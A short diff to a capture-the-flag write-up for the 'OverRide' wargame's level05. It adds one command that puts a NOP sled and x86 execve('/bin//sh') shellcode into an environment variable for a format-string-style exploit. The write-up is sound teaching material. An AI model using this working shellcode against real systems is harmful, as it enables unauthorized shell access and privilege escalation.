@@ -30,6 +30,7 @@ aaaa0x640xf7fcfac00xf7ec3add0xffffd6df0xffffd6de(nil)0xffffffff0xffffd7640xf7fdb
 Now we need to find what and to where to overwrite with because the main function doesn't return so we can't do return2libc. Here you can put the shellcode in buffer or env and we decide to put the shell code in the environment variable with a bunch of NOP to make our life easier
 
 ```shell
+level05@OverRide:~$ export A=$(python -c "print '\x90'*1000 + '\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'")
 level05@OverRide:~$ /tmp/a.out
 [...]
 Environment vector:
